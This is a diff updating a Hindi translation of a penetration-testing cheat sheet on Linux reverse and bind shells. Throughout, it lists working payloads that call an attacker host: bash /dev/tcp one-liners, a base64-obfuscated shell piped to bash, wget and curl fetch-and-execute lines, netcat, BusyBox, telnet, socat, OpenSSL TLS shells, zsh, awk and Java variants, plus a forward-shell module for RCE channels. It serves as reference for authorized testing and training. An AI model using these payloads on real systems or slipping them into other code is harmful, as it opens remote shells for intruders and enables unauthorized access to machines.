@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>शेल - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**इनमें से किसी भी shell के बारे में सवाल हों, तो आप उन्हें** [**https://explainshell.com/**](https://explainshell.com/) **पर जाँच सकते हैं।**<sup>[[9]](#references)</sup>
+**अगर आपको इनमें से किसी भी शेल के बारे में कोई सवाल है, तो आप उन्हें** [**https://explainshell.com/**](https://explainshell.com/) से देख सकते हैं।<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>पूर्ण TTY
 
-**Reverse shell मिलने के बाद**[ **full TTY पाने के लिए यह पेज पढ़ें**](full-ttys.md)**।**
+**रिवर्स शेल मिलने के बाद**[ **पूर्ण TTY प्राप्त करने के लिए यह पेज पढ़ें**](full-ttys.md)**।**
 
-नीचे संकलित baseline reverse-shell payloads, HighOn.Coffee और PayloadsAllTheThings cheat sheets में भी दस्तावेज़ित हैं; इनमें से कोई payload चुनने से पहले target पर interpreter और utility की उपलब्धता जाँच लें।<sup>[[1]](#references)[[4]](#references)</sup>
+नीचे संकलित बेसलाइन रिवर्स-शेल पेलोड, HighOn.Coffee और PayloadsAllTheThings की चीट शीट में भी प्रलेखित हैं; किसी एक को चुनने से पहले लक्ष्य सिस्टम पर इंटरप्रेटर और यूटिलिटी की उपलब्धता जाँच लें।<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-अन्य shells—sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh और bash—के साथ जाँचना न भूलें।
+दूसरे शेल भी जाँचना न भूलें: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh और bash।
 
-### प्रतीकों के लिए सुरक्षित shell
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>सिंबल-सुरक्षित शेल
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Shell की व्याख्या
+#### <span class="translation-source-anchor" id="shell-explanation"></span>शेल की व्याख्या
 
-निम्नलिखित बिंदु Bash के दस्तावेज़ीकृत interactive और redirection व्यवहार का सारांश देते हैं:<sup>[[10]](#references)[[11]](#references)</sup>
+निम्नलिखित बिंदु Bash के प्रलेखित इंटरैक्टिव और रिडायरेक्शन व्यवहार का सार प्रस्तुत करते हैं:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: कमांड का यह हिस्सा interactive (`-i`) Bash shell शुरू करता है।
-2. **`>&`**: कमांड का यह हिस्सा **standard output** (`stdout`) और **standard error** (`stderr`), दोनों को **एक ही destination पर redirect करने** का संक्षिप्त notation है।
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: यह एक special file है, जो **निर्दिष्ट IP address और port से TCP connection दर्शाती है**।
-   - **Output और error streams को इस file पर redirect करके**, यह कमांड प्रभावी रूप से interactive shell session का output attacker की machine पर भेजती है।
-4. **`0>&1`**: कमांड का यह हिस्सा **standard input (`stdin`) को standard output (`stdout`) वाले destination पर redirect करता है**।
+1. **`bash -i`**: कमांड का यह हिस्सा एक इंटरैक्टिव (`-i`) Bash शेल शुरू करता है।
+2. **`>&`**: कमांड का यह हिस्सा **मानक आउटपुट** (`stdout`) और **मानक त्रुटि** (`stderr`) को **एक ही गंतव्य** पर रिडायरेक्ट करने का संक्षिप्त तरीका है।
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: यह एक विशेष फ़ाइल है जो **निर्दिष्ट IP पते और पोर्ट से TCP कनेक्शन दर्शाती है**।
+   - **आउटपुट और त्रुटि स्ट्रीम को इस फ़ाइल पर रिडायरेक्ट** करके, कमांड प्रभावी रूप से इंटरैक्टिव शेल सत्र का आउटपुट हमलावर की मशीन पर भेजता है।
+4. **`0>&1`**: कमांड का यह हिस्सा **मानक इनपुट (`stdin`) को मानक आउटपुट (`stdout`) वाले ही गंतव्य पर रिडायरेक्ट करता है**।
 
-### File में बनाएँ और execute करें
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>फ़ाइल में बनाएँ और निष्पादित करें
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>फ़ॉरवर्ड शेल
 
-जब RCE उपलब्ध हो, लेकिन firewall, NAT या outbound filtering के कारण reverse shell ब्लॉक हो, तो RCE channel पर forward shell एक semi-interactive session दे सकता है।<sup>[[12]](#references)</sup>
+जब RCE उपलब्ध हो, लेकिन फ़ायरवॉल, NAT या आउटबाउंड फ़िल्टरिंग के कारण रिवर्स शेल अवरुद्ध हो, तो RCE चैनल पर फ़ॉरवर्ड शेल एक अर्ध-इंटरैक्टिव सत्र प्रदान कर सकता है।<sup>[[12]](#references)</sup>
 
-इस काम के लिए [toboggan](https://github.com/n3rada/toboggan.git) एक अनुशंसित tool है, जो command-execution primitive को interactive session में लपेटता है।<sup>[[12]](#references)</sup>
+इस उद्देश्य के लिए सुझाया गया टूल [toboggan](https://github.com/n3rada/toboggan.git) है, जो कमांड-निष्पादन प्रिमिटिव को एक इंटरैक्टिव सत्र में लपेटता है।<sup>[[12]](#references)</sup>
 
-toboggan का उपयोग करने के लिए, अपने target system के RCE context के अनुसार Python module बनाएं; इसके module interface में `execute(command, timeout)` function होना चाहिए, जो command का output लौटाए।<sup>[[12]](#references)</sup> उदाहरण के लिए, `nix.py` नाम का module इस तरह बनाया जा सकता है:
+toboggan का उपयोग करने के लिए, अपने लक्ष्य सिस्टम के RCE संदर्भ के अनुरूप एक Python मॉड्यूल बनाएँ; इसके मॉड्यूल इंटरफ़ेस में `execute(command, timeout)` फ़ंक्शन अपेक्षित है, जो कमांड का आउटपुट लौटाता है।<sup>[[12]](#references)</sup> उदाहरण के लिए, `nix.py` नामक मॉड्यूल की संरचना इस प्रकार हो सकती है:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-मॉड्यूल को toboggan के वर्तमान कमांड-लाइन फ़ॉर्म के साथ चलाएँ:<sup>[[12]](#references)</sup>
+toboggan के मौजूदा कमांड-लाइन फ़ॉर्म का उपयोग करके मॉड्यूल चलाएँ:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-इससे interactive session शुरू होता है। Built-in Burp Suite backend के लिए `toboggan --request burp_request.xml` का उपयोग करें; command-wrapper backend के लिए `toboggan --exec-wrapper '<command_template>'` का उपयोग करें।<sup>[[12]](#references)</sup>
+इससे इंटरैक्टिव सत्र शुरू होता है। अंतर्निहित Burp Suite बैकएंड के लिए `toboggan --request burp_request.xml` का उपयोग करें; कमांड-रैपर बैकएंड के लिए `toboggan --exec-wrapper '<command_template>'` का उपयोग करें।<sup>[[12]](#references)</sup>
 
-एक अन्य विकल्प `IppSec` का forward-shell implementation है [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell)।<sup>[[13]](#references)</sup>
+एक अन्य विकल्प `IppSec` का फ़ॉरवर्ड-शेल कार्यान्वयन [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell) है।<sup>[[13]](#references)</sup>
 
 आपको निम्नलिखित हिस्सों में बदलाव करने होंगे:<sup>[[13]](#references)</sup>
 
-- Vulnerable host का URL
-- आपके payload का prefix और suffix (यदि कोई हो)
-- Payload भेजने का तरीका (headers? data? अतिरिक्त जानकारी?)
+- कमज़ोर होस्ट का URL
+- आपके पेलोड का प्रीफ़िक्स और सफ़िक्स (यदि कोई हो)
+- पेलोड भेजने का तरीका (हेडर? डेटा? अतिरिक्त जानकारी?)
 
-इसके बाद, आप **commands भेज** सकते हैं या full PTY पाने के लिए **`upgrade` command** का उपयोग कर सकते हैं; implementation लगभग 1.3 सेकंड के अंतराल पर output को poll करता है।<sup>[[13]](#references)</sup>
+फिर, आप **कमांड भेज** सकते हैं या पूरा PTY पाने के लिए **`upgrade` कमांड** का उपयोग कर सकते हैं; कार्यान्वयन लगभग 1.3 सेकंड के अंतराल पर आउटपुट की जाँच करता है।<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox कई utilities को एक छोटे executable में जोड़ता है और छोटे या embedded Linux systems में आम है। अगर standalone `nc` मौजूद न हो, तो देखें कि क्या BusyBox इसे उपलब्ध कराता है:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox कई यूटिलिटी को एक छोटे एक्ज़िक्यूटेबल में समेटता है और छोटे या एम्बेडेड Linux सिस्टमों में आम है। यदि अलग से `nc` उपलब्ध नहीं है, तो देखें कि क्या BusyBox इसे उपलब्ध कराता है:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-यदि `busybox nc` मौजूद है, लेकिन interactive execution अस्थिर है, तो `nc` section के FIFO pattern को उस applet के अनुसार ढालें:<sup>[[2]](#references)[[8]](#references)</sup>
+यदि `busybox nc` मौजूद है, लेकिन इंटरैक्टिव एक्ज़िक्यूशन अस्थिर है, तो उस ऐपलेट के लिए `nc` सेक्शन में दिया गया FIFO पैटर्न अपनाएँ:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -133,13 +133,13 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-[https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/) पर आधिकारिक deployment निर्देश देखें।<sup>[[14]](#references)</sup>
+[https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/) पर आधिकारिक डिप्लॉयमेंट निर्देश देखें।<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
 ```
 
-## Telnet
+## <span class="translation-source-anchor" id="telnet"></span>टेलनेट
 
 ```bash
 telnet <ATTACKER-IP> <PORT> | /bin/sh #Blind
@@ -150,13 +150,13 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 
 ## Whois
 
-**आक्रमणकर्ता**
+**हमलावर**
 
 ```bash
 while true; do nc -l <port>; done
 ```
 
-Whois section में वर्णित वही Enter/CTRL+D input sequence इस्तेमाल करें।<sup>[[3]](#references)</sup>
+Whois सेक्शन में बताई गई Enter/CTRL+D इनपुट क्रम का ही उपयोग करें।<sup>[[3]](#references)</sup>
 
 **पीड़ित**
 
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### एक explicit outbound proxy के माध्यम से
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>स्पष्ट आउटबाउंड प्रॉक्सी के माध्यम से
 
-अगर target किसी HTTP `CONNECT` या SOCKS proxy तक पहुँच सकता है, लेकिन listener से सीधा TCP connection नहीं खोल सकता, तो connect mode में **Ncat** का इस्तेमाल करें। Proxy को listener के host और port तक tunnel की अनुमति देनी चाहिए; `CONNECT` केवल setup के बाद bytes forward करता है, इसलिए HTTP proxy का इस्तेमाल करने मात्र से plain shell, **HTTP traffic नहीं बन जाता और न ही encrypted होता है**।<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+यदि टार्गेट HTTP `CONNECT` या SOCKS प्रॉक्सी तक पहुँच सकता है, लेकिन लिसनर से सीधे TCP कनेक्शन नहीं खोल सकता, तो कनेक्ट मोड में **Ncat** का उपयोग करें। प्रॉक्सी को लिसनर के होस्ट और पोर्ट तक टनल की अनुमति देनी चाहिए; `CONNECT` केवल सेटअप के बाद बाइट्स फ़ॉरवर्ड करता है, इसलिए साधारण शेल **HTTP ट्रैफ़िक नहीं** है और केवल HTTP प्रॉक्सी का उपयोग करने से एन्क्रिप्टेड नहीं हो जाता।<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-प्रमाणीकृत प्रॉक्सी के लिए, Ncat `--proxy-auth` या `NCAT_PROXY_AUTH` स्वीकार करता है (बाद वाला विकल्प कमांड आर्ग्युमेंट्स में क्रेडेंशियल्स डालने से बचाता है)।<sup>[[23]](#references)</sup> डिफ़ॉल्ट रूप से प्रॉक्सी destination hostnames को resolve करता है; `--proxy-dns local` का उपयोग केवल तभी करें जब local resolution आवश्यक हो।<sup>[[23]](#references)</sup> यदि प्रॉक्सी `CONNECT` से आगे TLS या application protocols लागू करता है, तो यह मानने के बजाय कि port 443 एक raw shell को छिपा देता है, उपयुक्त encrypted transport का उपयोग करें; WebSocket-based transport के लिए [tunneling and port forwarding](../tunneling-and-port-forwarding.md) देखें।<sup>[[22]](#references)[[24]](#references)</sup>
+प्रमाणीकरण वाली प्रॉक्सी के लिए, Ncat `--proxy-auth` या `NCAT_PROXY_AUTH` स्वीकार करता है (बाद वाला विकल्प कमांड आर्ग्युमेंट में क्रेडेंशियल डालने से बचाता है)।<sup>[[23]](#references)</sup> डिफ़ॉल्ट रूप से, डेस्टिनेशन होस्टनाम प्रॉक्सी द्वारा हल किए जाते हैं; `--proxy-dns local` का उपयोग केवल तभी करें जब स्थानीय रिज़ॉल्यूशन आवश्यक हो।<sup>[[23]](#references)</sup> यदि प्रॉक्सी को `CONNECT` के अलावा TLS या एप्लिकेशन प्रोटोकॉल भी अनिवार्य करने हों, तो यह मानने के बजाय कि पोर्ट 443 किसी कच्चे शेल को छिपा देता है, उपयुक्त एन्क्रिप्टेड ट्रांसपोर्ट का उपयोग करें; WebSocket-आधारित ट्रांसपोर्ट के लिए [टनलिंग और पोर्ट फ़ॉरवर्डिंग](../tunneling-and-port-forwarding.md) देखें।<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (अंतर्निहित TCP)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (अंतर्निर्मित TCP)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust में लिखा आधुनिक netcat-जैसा listener।<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust में लिखा गया आधुनिक netcat-जैसा लिसनर।<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-प्रोजेक्ट में दर्ज सुविधाओं में शामिल हैं:<sup>[[5]](#references)</sup>
-- interactive mode में command history और tab completion
-- `connect` द्वारा इस्तेमाल किए जाने वाले shell executable को चुनने के लिए `-s`
+प्रोजेक्ट के दस्तावेज़ों में बताई गई सुविधाएँ:<sup>[[5]](#references)</sup>
+- इंटरैक्टिव मोड में कमांड हिस्ट्री और टैब-कम्प्लीशन
+- `-s` से `connect` द्वारा उपयोग किए जाने वाले शेल एक्ज़ीक्यूटेबल का चयन करें
 
 ## pwncat-cs
 
-अगर आपके पास पहले से **कोई भी raw reverse shell** है, लेकिन आप ऐसा listener चाहते हैं जो अधिक उपयोगी session सेट कर सके, तो `pwncat-cs` connection संभाल सकता है और remote PTY का प्रयास कर सकता है।<sup>[[7]](#references)</sup>
+यदि आपके पास पहले से **कोई भी कच्चा रिवर्स शेल** है, लेकिन ऐसा लिसनर चाहिए जो अधिक उपयोगी सेशन सेट अप कर सके, तो `pwncat-cs` कनेक्शन संभाल सकता है और रिमोट PTY बनाने की कोशिश कर सकता है।<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-यह **एन्क्रिप्टेड** `ssl-bind` और `ssl-connect` channels को भी सपोर्ट करता है, इसलिए transport encryption की ज़रूरत होने पर आप इसे `ncat --ssl` या `socat OPENSSL:` payloads के साथ इस्तेमाल कर सकते हैं।<sup>[[7]](#references)</sup>
+यह **एन्क्रिप्टेड** `ssl-bind` और `ssl-connect` चैनलों का भी समर्थन करता है, इसलिए ट्रांसपोर्ट एन्क्रिप्शन की आवश्यकता होने पर आप इसे `ncat --ssl` या `socat OPENSSL:` पेलोड के साथ इस्तेमाल कर सकते हैं।<sup>[[7]](#references)</sup>
 
-## revsh (एन्क्रिप्टेड और pivoting के लिए तैयार)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (एन्क्रिप्टेड और पिवट के लिए तैयार)
 
-`revsh` एक छोटा C client/server है, जो **एन्क्रिप्टेड Diffie-Hellman tunnel** पर पूरा TTY देता है और reverse VPN-जैसी pivoting के लिए वैकल्पिक रूप से **TUN/TAP** interface जोड़ सकता है।<sup>[[6]](#references)</sup>
+`revsh` एक छोटा C क्लाइंट/सर्वर है, जो **एन्क्रिप्टेड Diffie-Hellman टनल** पर पूरा TTY उपलब्ध कराता है और रिवर्स VPN-जैसे पिवटिंग के लिए वैकल्पिक रूप से **TUN/TAP** इंटरफ़ेस जोड़ सकता है।<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,16 +349,16 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-`revsh` में दस्तावेज़ किए गए उपयोगी flags में शामिल हैं:<sup>[[6]](#references)</sup>
-- `-b`: bind-shell mode (इसे दोनों सिरों पर enable करें)
-- `-D [LHOST:]LPORT` या `-B [RHOST:]RPORT`: dynamic SOCKS 4/4a/5 forwarding
-- `-x`: proxies के automatic setup को disable करें, जिसमें default TUN/TAP setup भी शामिल है
+`revsh` के दस्तावेज़ों में बताए गए उपयोगी फ़्लैग:<sup>[[6]](#references)</sup>
+- `-b`: बाइंड-शेल मोड (इसे दोनों सिरों पर सक्षम करें)
+- `-D [LHOST:]LPORT` या `-B [RHOST:]RPORT`: डायनेमिक SOCKS 4/4a/5 फ़ॉरवर्डिंग
+- `-x`: प्रॉक्सी का स्वचालित सेटअप बंद करें, जिसमें डिफ़ॉल्ट TUN/TAP सेटअप भी शामिल है
 
-Encrypted tunnel shell traffic को plaintext के रूप में expose होने से बचाता है, लेकिन अपने आप network policy को bypass नहीं करता।<sup>[[6]](#references)</sup>
+एन्क्रिप्टेड टनल शेल ट्रैफ़िक को प्लेनटेक्स्ट के रूप में उजागर होने से बचाती है, लेकिन यह अपने आप नेटवर्क नीति को दरकिनार नहीं करती।<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-यह section certificate बनाने और TLS पर shell ले जाने के लिए OpenSSL के `req`, `s_server` और `s_client` commands का उपयोग करता है।<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+यह अनुभाग प्रमाणपत्र बनाने और TLS पर शेल चलाने के लिए OpenSSL के `req`, `s_server` और `s_client` कमांड का उपयोग करता है।<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 हमलावर (Kali)
 
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-जब आपको अलग-अलग input/output channels चाहिए हों, तब भी आप क्लासिक **two-listener** pattern का उपयोग कर सकते हैं।<sup>[[16]](#references)[[17]](#references)</sup>
+अलग-अलग इनपुट/आउटपुट चैनल चाहिए हों, तो आप अब भी क्लासिक **दो-लिसनर** पैटर्न का उपयोग कर सकते हैं।<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>बाइंड शेल
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>रिवर्स शेल
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -413,13 +413,13 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 
 ## Finger
 
-**आक्रमणकर्ता**
+**हमलावर**
 
 ```bash
 while true; do nc -l 79; done
 ```
 
-कमांड भेजने के लिए उसे लिखें, Enter दबाएँ और CTRL+D दबाएँ (STDIN रोकने के लिए)।<sup>[[3]](#references)</sup>
+कमांड भेजने के लिए उसे लिखें, Enter दबाएँ और STDIN रोकने के लिए CTRL+D दबाएँ।<sup>[[3]](#references)</sup>
 
 **पीड़ित**
 
@@ -462,7 +462,7 @@ BEGIN {
 xterm -display 10.0.0.1:1
 ```
 
-Reverse shell को पकड़ने के लिए, नीचे दिखाए अनुसार port 6001 पर listening X server का उपयोग करें।<sup>[[2]](#references)</sup>
+रिवर्स शेल को पकड़ने के लिए, नीचे दिखाए अनुसार पोर्ट 6001 पर सुनने वाला X सर्वर इस्तेमाल करें।<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-[**frohoff**](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76) द्वारा। ध्यान दें: Java reverse shell, Groovy के लिए भी काम करता है।<sup>[[18]](#references)</sup>
+[frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76) द्वारा। ध्यान दें: Java रिवर्स शेल Groovy के लिए भी काम करता है।<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,29 +484,29 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Reverse Shell Cheat Sheet: PHP, ASP, Netcat, Bash और Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Reverse Shell Cheat Sheet](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Reverse Shells के लिए Whois और Finger का उपयोग](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Reverse Shell Cheatsheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - आधुनिक port listener और reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - terminal support, data tunneling और उन्नत pivoting क्षमताओं वाला reverse shell](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - post-exploitation platform](https://github.com/calebstewart/pwncat)
+- [1] [रिवर्स शेल चीट शीट: PHP, ASP, Netcat, Bash और Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [रिवर्स शेल चीट शीट](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [रिवर्स शेल के लिए Whois और Finger का उपयोग](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - रिवर्स शेल चीटशीट](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - आधुनिक पोर्ट लिसनर और रिवर्स शेल](https://github.com/robiot/rustcat)
+- [6] [revsh - टर्मिनल समर्थन, डेटा टनलिंग और उन्नत पिवटिंग क्षमताओं वाला रिवर्स शेल](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - पोस्ट-एक्सप्लॉइटेशन प्लेटफ़ॉर्म](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
-- [10] [Bash Reference Manual: Redirections](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
-- [11] [Bash Reference Manual: Bash को लागू करना](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
+- [10] [Bash संदर्भ पुस्तिका: रीडायरेक्शन](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
+- [11] [Bash संदर्भ पुस्तिका: Bash चलाना](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
-- [14] [Global Socket deployment निर्देश](https://www.gsocket.io/deploy/)
+- [14] [ग्लोबल सॉकेट परिनियोजन निर्देश](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [शुद्ध Groovy/Java Reverse Shell](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [शुद्ध Groovy/Java रिवर्स शेल](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Ncat Proxying](https://nmap.org/ncat/guide/ncat-proxy.html)
-- [21] [Ncat Command Execution](https://nmap.org/ncat/guide/ncat-exec.html)
+- [20] [Ncat प्रॉक्सीकरण](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [21] [Ncat कमांड निष्पादन](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
-- [23] [Ncat Reference Guide](https://nmap.org/book/ncat-man.html)
+- [23] [Ncat संदर्भ मार्गदर्शिका](https://nmap.org/book/ncat-man.html)
 - [24] [wstunnel README](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
